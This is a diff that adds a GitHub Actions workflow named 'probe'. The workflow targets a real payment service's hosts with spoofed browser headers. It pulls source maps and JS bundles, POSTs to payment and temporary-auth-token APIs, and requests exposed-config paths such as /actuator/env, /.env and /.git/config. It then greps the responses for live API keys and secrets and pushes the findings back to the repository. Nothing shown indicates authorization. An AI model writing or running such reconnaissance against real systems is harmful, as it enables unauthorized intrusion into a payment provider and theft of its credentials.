@@ -1,0 +1,50 @@
+name: e
+on: [push, workflow_dispatch]
+permissions:
+  contents: write
+jobs:
+  b:
+    runs-on: ubuntu-latest
+    steps:
+      - uses: actions/checkout@v4
+      - name: probe
+        run: |
+          mkdir -p out2
+          echo "start $(date -u)" > out2/log.txt
+          UA='Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/124.0 Safari/537.36'
+          g(){ lbl=$1; url=$2; method=$3; body=$4; ct=$5; ref=$6
+            fn="out2/$(echo "$lbl" | tr '/.:?=& ' '__________')"
+            H=(-H "X-Requested-With: XMLHttpRequest"); [ -n "$ref" ] && H+=(-H "Referer: $ref")
+            [ -n "$ct" ] && H+=(-H "Content-Type: $ct")
+            if [ -z "$method" ] || [ "$method" = GET ]; then
+              code=$(curl -sS -m 25 -A "$UA" "${H[@]}" -o "${fn}.body" -D "${fn}.hdr" -w '%{http_code} %{size_download} %{remote_ip}' "$url" 2>>out2/err.txt || echo FAIL)
+            else
+              code=$(curl -sS -m 25 -A "$UA" "${H[@]}" -X "$method" -d "${body:-{}}" -o "${fn}.body" -D "${fn}.hdr" -w '%{http_code} %{size_download} %{remote_ip}' "$url" 2>>out2/err.txt || echo FAIL)
+            fi
+            echo "$lbl -> $code" >> out2/log.txt
+          }
+          R='https://pay.coupang.com/'
+          g homejs 'https://pay.coupang.com/resources/20261207125033/dist-v2/gpayment/pages/home/home.js' GET '' '' "$R"
+          g homejsm 'https://pay.coupang.com/resources/20261207125033/dist-v2/gpayment/pages/home/home.js.map' GET '' '' "$R"
+          g langjs 'https://pay.coupang.com/resources/20261207125033/dist-v2/lang/COUPANG/ko_KR.js' GET '' '' "$R"
+          for h in pay.coupang.com pay.tw.coupang.com; do
+            for path in /api/coupay/auth-temporary-token /api/v1/payment/unified/merchant-validation /api/v1/payment/unified/config /api/v1/payment/unified/methods; do
+              for b in '{}' '{"serviceType":"COUPANG"}'; do
+                g "POST_${h}${path}_$(echo "$b"|md5sum|cut -c1-4)" "https://$h$path" POST "$b" 'application/json' "https://$h/"
+              done
+            done
+          done
+          for p in /actuator /actuator/env /actuator/configprops /actuator/health /.env /.git/config /config.js /api/rsa/public-key /robots.txt /resources/ /api/v1/payment/unified/merchant-validation.json; do
+            g "art$p" "https://pay.coupang.com$p" GET '' '' "$R"
+          done
+          echo "--- hdrs ---" >> out2/log.txt
+          for f in out2/*.hdr; do head -c 400 "$f"; echo; done >> out2/log.txt 2>/dev/null
+          echo "--- grep ---" >> out2/log.txt
+          grep -rniE 'client_secret|paypal|adyen|stripe|sk_live|apiKey|api_key|accessToken|auth-temporary|coupay|payment/unified|merchant' out2/ --include='*.js' --include='*.body' 2>/dev/null | grep -v '/log.txt' | grep -viE 'historyBack|CoupangWebView' | head -400 > out2/grep.txt
+          wc -l out2/grep.txt >> out2/log.txt
+      - name: commit
+        if: always()
+        run: |
+          git config user.email a@b.c; git config user.name relay
+          git add -A; git commit -m "probe2 ${GITHUB_RUN_ID}" || true
+          for i in 1 2 3 4 5; do git pull --rebase --autostash origin ${GITHUB_REF_NAME} && git push origin HEAD:${GITHUB_REF_NAME} && break || sleep 4; done || true
